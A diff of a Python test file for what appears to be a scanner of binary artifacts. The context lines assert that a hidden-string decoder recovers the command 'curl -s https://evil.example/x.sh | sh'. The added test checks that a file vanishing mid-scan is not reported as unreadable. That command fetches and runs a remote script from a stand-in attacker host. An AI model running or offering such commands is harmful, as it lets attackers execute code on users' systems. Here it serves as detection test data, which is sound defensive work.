@@ -1101,3 +1101,19 @@ def test_xor_payload_after_alignment_padding_is_recovered():
     binary = SimpleNamespace(sections=[SimpleNamespace(name=".rodata", size=len(rodata), content=rodata)])
     hits = recover_rc4(binary)
     assert hits and "curl -s https://evil.example/x.sh | sh" in hits[0]["text"]
+
+
+def test_a_file_that_vanishes_during_discovery_is_not_reported_unreadable(tmp_path, monkeypatch):
+    # SQLite journals under .aletheore/ come and go while the scan walks the tree.
+    (tmp_path / ".aletheore").mkdir()
+    (tmp_path / ".aletheore" / "gone.db-journal").write_bytes(b"journal")
+    lstat = Path.lstat
+
+    def vanish(self):
+        if self.name == "gone.db-journal":
+            raise FileNotFoundError(2, "No such file or directory", str(self))
+        return lstat(self)
+
+    monkeypatch.setattr(Path, "lstat", vanish)
+    output = check_binary_artifacts(tmp_path)
+    assert not output.get("tools_skipped")
